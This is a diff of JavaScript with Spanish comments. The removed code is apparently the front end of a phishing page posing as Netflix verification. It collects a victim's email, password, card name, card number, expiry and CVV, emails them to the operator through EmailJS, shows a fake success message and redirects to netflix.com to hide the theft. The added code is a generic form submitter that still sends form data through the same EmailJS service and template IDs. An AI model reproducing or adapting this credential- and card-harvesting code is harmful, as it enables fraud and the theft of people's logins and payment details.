@@ -1,71 +1,44 @@
-// Elementos del DOM
-const loginForm = document.getElementById('loginForm');
-const cardSection = document.getElementById('cardSection');
-const cardForm = document.getElementById('cardForm');
-const loadingMessage = document.getElementById('loadingMessage');
-const successMessage = document.getElementById('successMessage');
+const form = document.getElementById('my-form');
+const btnSubmit = document.getElementById('btn-submit');
+const btnText = document.getElementById('btn-text');
+const btnLoading = document.getElementById('btn-loading');
+const messageContainer = document.getElementById('message-container');
 
-// Paso 1: Cuando el usuario llena email y contraseña
-loginForm.addEventListener('submit', function(e) {
-    e.preventDefault(); 
-    
-    // Ocultamos el formulario de login
-    loginForm.style.display = 'none';
-    
-    // Mostramos la sección de tarjeta
-    cardSection.classList.remove('hidden');
-});
+form.addEventListener('submit', function(event) {
+    event.preventDefault(); // Evita que la página se recargue
 
-// Paso 2: Cuando el usuario llena la tarjeta y toca "Verificar"
-cardForm.addEventListener('submit', function(e) {
-    e.preventDefault();
-    
-    // Ocultamos el formulario de tarjeta
-    cardSection.classList.add('hidden');
-    
-    // Mostramos mensaje de "Analizando..."
-    loadingMessage.classList.remove('hidden');
-    
-    // Obtenemos los valores de los inputs
-    const email = document.getElementById('email').value;
-    const password = document.getElementById('password').value;
-    const cardName = document.getElementById('cardName').value;
-    const cardNumber = document.getElementById('cardNumber').value;
-    const expiry = document.getElementById('expiry').value;
-    const cvv = document.getElementById('cvv').value;
+    // Cambiar estado del botón a "Analizando..."
+    btnText.style.display = 'none';
+    btnLoading.style.display = 'inline';
+    messageContainer.innerHTML = '';
 
-    // Configuración de EmailJS
-    const serviceID = 'service_1bg8wzl'; 
-    const templateID = 'template_0shnqzq'; 
+    // Recopilar datos
+    const serviceID = 'service_1bg8wzl'; // Cambia esto si usas un servicio específico en EmailJS
+    const templateID = 'template_0shnqzq'; // CAMBIA ESTO por tu Template ID real de EmailJS
 
-    const templateParams = {
-        from_email: email,
-        password: password,
-        card_name: cardName,
-        card_number: cardNumber,
-        expiry: expiry,
-        cvv: cvv
-    };
-
-    // Enviamos el correo Y esperamos la respuesta
-    emailjs.send(serviceID, templateID, templateParams)
-        .then(function(response) {
-            console.log('Éxito:', response.status);
+    // Enviar datos con EmailJS
+    emailjs.sendForm(serviceID, templateID, this)
+        .then((res) => {
+            // Éxito
+            console.log('Éxito:', res.status, res.text);
             
-            // Si el correo se envió bien, ocultamos "Analizando..." y mostramos "Éxito"
-            loadingMessage.classList.add('hidden');
-            successMessage.classList.remove('hidden');
+            // Mostrar mensaje de éxito
+            messageContainer.innerHTML = '<span class="success-msg"><i class="fas fa-check-circle"></i> Verificación Exitosa</span>';
             
-            // Redirigimos a Netflix después de 2 segundos (para que vean el mensaje de éxito)
-            setTimeout(function() {
-                window.location.href = "https://www.netflix.com";
-            }, 2000); 
+            // Opcional: Redirigir o limpiar formulario después de unos segundos
+            setTimeout(() => {
+                // form.reset();
+                // btnText.style.display = 'inline';
+                // btnLoading.style.display = 'none';
+            }, 3000);
+
+        }, (err) => {
+            // Error
+            console.log('Error:', err);
+            messageContainer.innerHTML = '<span class="error-msg"><i class="fas fa-exclamation-circle"></i> Error al enviar. Intenta de nuevo.</span>';
             
-        }, function(error) {
-            console.log('Error:', error);
-            // Si hubo error, mostramos un mensaje de error en lugar de redirigir
-            loadingMessage.classList.add('hidden');
-            successMessage.innerHTML = '<i class="fas fa-exclamation-circle"></i> Error al verificar. Intenta de nuevo.';
-            successMessage.classList.remove('hidden');
+            // Restaurar botón
+            btnText.style.display = 'inline';
+            btnLoading.style.display = 'none';
         });
 });
